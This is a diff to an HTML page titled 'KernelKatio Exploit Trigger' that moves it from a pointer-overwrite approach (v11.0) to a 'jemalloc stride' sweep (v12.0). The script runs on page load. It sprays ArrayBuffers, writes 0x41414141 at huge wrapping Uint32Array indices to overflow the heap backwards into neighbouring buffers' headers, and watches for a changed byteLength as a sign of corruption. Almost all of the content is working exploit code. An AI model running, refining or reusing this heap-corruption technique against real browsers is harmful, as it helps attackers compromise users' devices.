@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v11.0 (Data Hijack)</title>
+    <title>KernelKatio Exploit Trigger v12.0 (Jemalloc Stride)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -14,7 +14,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v11.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v12.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
     <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
@@ -39,48 +39,56 @@
             const sizeParam = urlParams.get('size');
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
+            // Anzahl der 32-Bit Elemente pro Buffer
+            const ELEMENTS_PER_BUFFER = TARGET_SIZE / 4;
+            
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- DATA HIJACK v11.0 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- JEMALLOC STRIDE SWEEP v12.0 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Spray: ArrayBuffers und Views
-                let buffers = [];
-                let views = [];
-                for (let i = 0; i < 2000; i++) {
-                    let buf = new ArrayBuffer(TARGET_SIZE);
-                    buffers.push(buf);
-                    views.push(new Uint32Array(buf));
+                // 1. Spray: Viele Buffer
+                let spray = [];
+                for (let i = 0; i < 1000; i++) {
+                    spray.push(new ArrayBuffer(TARGET_SIZE));
                 }
-                uiLog(`Phase 1: Sprayed 2000 ArrayBuffers + Views.`);
+                uiLog(`Phase 1: Sprayed 1000 ArrayBuffers of size ${TARGET_SIZE}.`);
 
                 // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Triggering backward overflow to corrupt data pointers...");
+                uiLog("Phase 2: Triggering JEMALLOC STRIDE backward overflow...");
 
                 let corrupted = false;
 
-                // 3. Overflow: Wir schreiben 0x41414141 rückwärts
-                for (let offset = 1; offset <= 65536; offset++) {
-                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
+                // 3. Stride Sweep: Wir springen in TARGET_SIZE-Schritten rückwärts
+                // Maximal 100 Buffer rückwärts
+                for (let chunk = 1; chunk <= 100; chunk++) {
                     
-                    try {
-                        vulnView32[hugeIndex] = 0x41414141; 
-                    } catch (e) {
-                        break; 
+                    // Berechne den Startindex für den vorherigen Buffer
+                    // (chunk * ELEMENTS_PER_BUFFER) Elemente rückwärts
+                    let baseIndex = 0xFFFFFFFF - (chunk * ELEMENTS_PER_BUFFER) + 1;
+                    
+                    // Wir überschreiben die letzten 16 Bytes des vorherigen Buffers (Header-Bereich)
+                    for (let i = 0; i < 4; i++) {
+                        try {
+                            vulnView32[baseIndex + i] = 0x41414141; 
+                        } catch (e) {
+                            break;
+                        }
                     }
 
-                    // 4. Check: Hat einer der Views plötzlich 0x41414141 an Offset 0?
-                    // Wenn ja, haben wir den m_vector Pointer korrumpiert!
-                    if (offset % 100 === 0) {
-                        for (let i = 0; i < views.length; i++) {
-                            if (views[i][0] === 0x41414141) {
-                                uiLog(`!!! [DATA POINTER CORRUPTED] !!!`, true);
-                                uiLog(`Hit at -${offset * 4} bytes. View ${i} is now pointing to 0x41414141!`, true);
-                                corrupted = true;
-                                break;
-                            }
+                    if (chunk % 10 === 0) {
+                        uiLog(`Swept ${chunk} chunks backwards...`);
+                    }
+
+                    // 4. Check: Hat einer der Buffer seine Länge geändert?
+                    for (let i = 0; i < spray.length; i++) {
+                        if (spray[i].byteLength !== TARGET_SIZE) {
+                            uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                            uiLog(`Hit at chunk -${chunk}. Buffer ${i} length is now: ${spray[i].byteLength}`, true);
+                            corrupted = true;
+                            break;
                         }
                     }
                     if (corrupted) break;
@@ -93,7 +101,7 @@
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
+                uiLog(`CRITICAL ERROR: ${errMsg}`, true);
                 statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
